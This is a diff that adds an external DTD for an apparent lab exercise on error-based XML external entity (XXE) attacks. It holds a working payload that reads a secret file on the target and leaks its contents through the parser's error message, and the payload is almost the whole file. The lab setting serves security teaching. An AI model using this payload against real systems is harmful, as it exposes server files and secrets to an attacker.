@@ -1,0 +1,7 @@
+<!-- Error-based XXE external DTD (Exercise 3). Host in lab/listener/www/err.dtd.
+     Reads the target file and splices its contents into a non-existent path so the
+     parser's "failed to load external entity" message leaks the contents. -->
+<!ENTITY % file SYSTEM "file:///opt/app/secret/error.txt">
+<!ENTITY % eval "<!ENTITY &#x25; err SYSTEM 'file:///nonexistent/%file;'>">
+%eval;
+%err;
